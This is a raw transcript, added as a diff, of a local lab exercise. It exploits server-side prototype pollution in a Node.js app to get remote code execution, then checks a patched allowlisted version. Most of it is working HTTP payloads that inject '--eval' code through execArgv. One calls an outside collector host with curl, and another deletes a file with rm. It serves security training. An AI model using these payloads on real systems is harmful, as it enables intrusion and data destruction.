@@ -1,0 +1,103 @@
+Remote code execution via server-side prototype pollution - raw transcript (local lab, verified)
+
+  lab :4700 (vulnerable server.js)  lab-secure :4701 (secure-server.js)  collector :4702 (collector.js)
+
+Fresh stack: /home/carlos/morale.txt present, collector log empty, no pollution.
+
+--- STEP 0: baseline (morale.txt present, lab not solved) ---
+GET /
+-> 200 ... <div class="unsolved-banner">Lab not solved yet</div> ...
+docker exec pp-rce-lab ls /home/carlos/
+-> morale.txt
+
+--- STEP 1: log in (wiener:peter; this lab grants admin rights up front) ---
+POST /login HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+username=wiener&password=peter
+-> 303 /my-account
+Set-Cookie: session=3a23f989dd2eea54f69853f3bc18b694; Path=/; HttpOnly
+
+--- STEP 2: the admin panel exposes 'Run maintenance jobs' ---
+GET /admin   (Cookie: session=3a23f989dd2eea54f69853f3bc18b694)
+-> 200 ... Run maintenance jobs form (checkboxes: db-cleanup, fs-cleanup)
+   hidden csrf=af9c1500bb703be58113b241da0b04ab
+   hidden sessionId=3a23f989dd2eea54f69853f3bc18b694
+
+--- STEP 3: detection gadget - pollute Object.prototype['json spaces'] ---
+POST /my-account/change-address HTTP/1.1
+Content-Type: application/json
+Cookie: session=3a23f989dd2eea54f69853f3bc18b694
+
+{"address_line_1":"X","__proto__":{"json spaces":10}}
+-> 200 (response pretty-printed with the polluted 10-space indent - POLLUTION CONFIRMED)
+{
+          "username": "wiener",
+          "firstname": "Peter",
+          "lastname": "Wiener",
+          "address_line_1": "X",
+          "address_line_2": "",
+          "city": "Portland",
+          "postcode": "97201",
+          "country": "USA",
+          "isAdmin": true
+}
+
+--- STEP 4: baseline - both maintenance jobs run normally ---
+POST /admin/jobs HTTP/1.1
+Content-Type: application/json
+Cookie: session=3a23f989dd2eea54f69853f3bc18b694
+
+{"csrf": "af9c1500bb703be58113b241da0b04ab", "sessionId": "3a23f989dd2eea54f69853f3bc18b694", "tasks": ["db-cleanup", "fs-cleanup"]}
+-> 200 (compact view of a body pretty-printed by the json spaces pollution)
+{"results": [{"description": "Database cleanup", "name": "db-cleanup", "success": true}, {"description": "Filesystem cleanup", "name": "fs-cleanup", "success": true}]}
+
+--- STEP 5: RCE probe - pollute Object.prototype.execArgv (the Collaborator step) ---
+POST /my-account/change-address HTTP/1.1
+Content-Type: application/json
+Cookie: session=3a23f989dd2eea54f69853f3bc18b694
+
+{"address_line_1":"X","__proto__":{"execArgv":["--eval=require('child_process').execSync('curl -d execargv-rce-confirmed http://collector:8888/execargv')"]}}
+-> 200 (accepted; pollution now live in the lab process)
+
+POST /admin/jobs   (same body as STEP 4)
+-> 200 (compact view) BOTH JOBS NOW FAIL - exactly like the official lab:
+   the --eval code ran in each forked child INSTEAD of the job script,
+   so no IPC 'success' message ever arrives.
+{"results": [{"description": "Database cleanup", "name": "db-cleanup", "success": false}, {"description": "Filesystem cleanup", "name": "fs-cleanup", "success": false}]}
+
+collector (GET http://localhost:4702/logs):
+  POST /execargv  body="execargv-rce-confirmed"
+  POST /execargv  body="execargv-rce-confirmed"
+   ^ out-of-band callback from inside the forked job process: RCE confirmed
+
+--- STEP 6: the exploit - delete /home/carlos/morale.txt ---
+POST /my-account/change-address HTTP/1.1
+Content-Type: application/json
+Cookie: session=3a23f989dd2eea54f69853f3bc18b694
+
+{"address_line_1":"X","__proto__":{"execArgv":["--eval=require('child_process').execSync('rm /home/carlos/morale.txt')"]}}
+-> 200 (accepted)
+
+POST /admin/jobs   (same body as STEP 4)
+-> 200 (compact view) both jobs report failure again - the rm already ran:
+{"results": [{"description": "Database cleanup", "name": "db-cleanup", "success": false}, {"description": "Filesystem cleanup", "name": "fs-cleanup", "success": false}]}
+
+--- STEP 7: solved ---
+GET /
+-> 200 ... <div class="solved-banner">Solved - congratulations!</div> ...
+docker exec pp-rce-lab ls /home/carlos/
+-> (empty)   (morale.txt is gone)
+
+--- STEP 8: secure variant on :4701 (allowlisted merge) ---
+POST /login wiener:peter -> 303 /my-account, session=e5a0f9ccabafc1f57778f8184943e9ec
+POST /my-account/change-address   {"address_line_1":"X","__proto__":{"json spaces":10}}
+-> 200 (response stays COMPACT - no pollution):
+{"username":"wiener","firstname":"Peter","lastname":"Wiener","address_line_1":"X","address_line_2":"","city":"Portland","postcode":"97201","country":"USA","isAdmin":true}
+
+POST /my-account/change-address   {"address_line_1":"X","__proto__":{"execArgv":["--eval=require('child_process').execSync('curl -d execargv-rce-confirmed http://collector:8888/execargv')"]}}
+-> 200 ('__proto__' is not in the allowlist, so the body is ignored)
+POST /admin/jobs   (csrf + sessionId + both tasks)
+-> 200 both jobs still SUCCEED (the job scripts really ran):
+{"results": [{"description": "Database cleanup", "name": "db-cleanup", "success": true}, {"description": "Filesystem cleanup", "name": "fs-cleanup", "success": true}]}
+collector hits before/after: 2/2 (no out-of-band interaction from the secure build)
